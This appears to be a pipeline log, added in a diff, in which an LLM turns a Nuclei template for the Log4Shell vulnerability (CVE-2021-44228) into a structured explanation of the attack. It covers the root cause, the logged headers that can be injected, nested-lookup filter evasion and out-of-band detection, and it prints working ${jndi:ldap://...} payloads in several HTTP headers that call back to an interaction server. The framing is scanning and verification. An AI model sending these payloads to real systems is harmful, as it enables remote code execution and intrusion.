@@ -1,0 +1,42 @@
+2026-08-08 12:45:17,321 - INFO     - Fetching content from URL using undetected-chromedriver: https://raw.githubusercontent.com/projectdiscovery/nuclei-templates/147ec4c5c6b23a49577ae3add487357168624ba0/http/cves/2021/CVE-2021-44228.yaml...
+2026-08-08 12:45:31,091 - INFO     - Found CVE ID(s): CVE-2021-44228
+2026-08-08 12:45:31,549 - INFO     - Requesting LLM to distill thought-template...
+2026-08-08 12:45:35,808 - INFO     - Distilled thought-template:
+### Vulnerability Class: Improper Input Handling and Expression Language Injection (JNDI Injection) in Apache Log4j2 <= 2.14.1 (CVE-2021-44228, CWE-20, CWE-917)
+
+**Core Principle / Root Cause**: The fundamental weakness lies in the lack of proper neutralization and validation of untrusted user-supplied input when processed by Log4j2's message lookup substitution engine. Specifically, Log4j2 permits JNDI (Java Naming and Directory Interface) references within configuration settings, log messages, and parameters, allowing attackers to force the application to interact with external, attacker-controlled LDAP, RMI, or DNS endpoints and dynamically load and execute arbitrary remote code.
+
+**Attack Pattern / Methodology**:
+- **Payload Structure**: The attack leverages Log4j's lookup syntax format, specifically utilizing the JNDI scheme (e.g., `${jndi:ldap://...}`). Bypass techniques (such as nested lookups like `${:-{{rand1}}}`) are often embedded within the payload to evade simple signature-based filters.
+- **Injection Vectors**: Attackers target any HTTP headers, parameters, or endpoints that are routinely logged by the application. Common injection vectors include `User-Agent`, `X-Forwarded-For`, `Referer`, `Cookie`, `Accept-Language`, and direct URI paths.
+- **Interaction & Execution Phase**: When Log4j2 evaluates and logs the tainted input, it parses the lookup string, initiates an outbound JNDI request to the specified external directory service (e.g., LDAP), and retrieves payloads that can lead to remote code execution (RCE) or out-of-band data exfiltration (OAST).
+
+**Detection / Verification Strategy**:
+- **Out-of-Band (OAST) Interaction**: Verification is typically performed passively or semi-actively by injecting payloads containing a unique domain identifier handled by an interaction server (such as `interactsh`).
+- **Protocol Confirmation**: Detection tools look for incoming DNS resolutions or LDAP queries originating from the targeted server that match the structure of the injected lookup strings, confirming that expression evaluation and external lookups are enabled and vulnerable.
+
+**Concrete Example Analysis**:
+The provided Nuclei template demonstrates how various HTTP request headers and parameters can be weaponized to test for CVE-2021-44228 via out-of-band interaction.
+
+```yaml
+http:
+  - raw:
+      - |
+        GET /?x=${jndi:ldap://${:-{{rand1}}}${:-{{rand2}}}.${hostName}.uri.{{interactsh-url}}/a} HTTP/1.1
+        Host: {{Hostname}}
+      - |
+        GET / HTTP/1.1
+        Host: {{Hostname}}
+        Accept: application/xml, application/json, text/plain, text/html, */${jndi:ldap://${:-{{rand1}}}${:-{{rand2}}}.${hostName}.accept.{{interactsh-url}}}
+        Accept-Encoding: ${jndi:ldap://${:-{{rand1}}}${:-{{rand2}}}.${hostName}.acceptencoding.{{interactsh-url}}}
+        Accept-Language: ${jndi:ldap://${:-{{rand1}}}${:-{{rand2}}}.${hostName}.acceptlanguage.{{interactsh-url}}}
+        Cookie: ${jndi:ldap://${:-{{rand1}}}${:-{{rand2}}}.${hostName}.cookiename.{{interactsh-url}}}=${jndi:ldap://${:-{{rand1}}}${:-{{rand2}}}.${hostName}.cookievalue.{{interactsh-url}}}
+        User-Agent: ${jndi:ldap://${:-{{rand1}}}${:-{{rand2}}}.${hostName}.useragent.{{interactsh-url}}}
+        X-Forwarded-For: ${jndi:ldap://${:-{{rand1}}}${:-{{rand2}}}.${hostName}.xforwardedfor.{{interactsh-url}}}
+```
+
+**Why the example works**:
+- **String Evaluation**: When the server logs values such as the `User-Agent`, `Cookie`, or URI parameter `x`, the Log4j2 logging library processes the string contents.
+- **Lookup Trigger**: Encountering `${jndi:ldap://...}` instructs the application to resolve the JNDI reference.
+- **Obfuscation / Evasion**: The use of nested variables like `${:-{{rand1}}}` prevents trivial static pattern matching while still forming a valid lookup string once evaluated.
+- **Interaction Capture**: The query reaches out to `{{interactsh-url}}`, causing a DNS query that the matchers (`interactsh_protocol` and regex patterns) catch to definitively verify vulnerability presence.
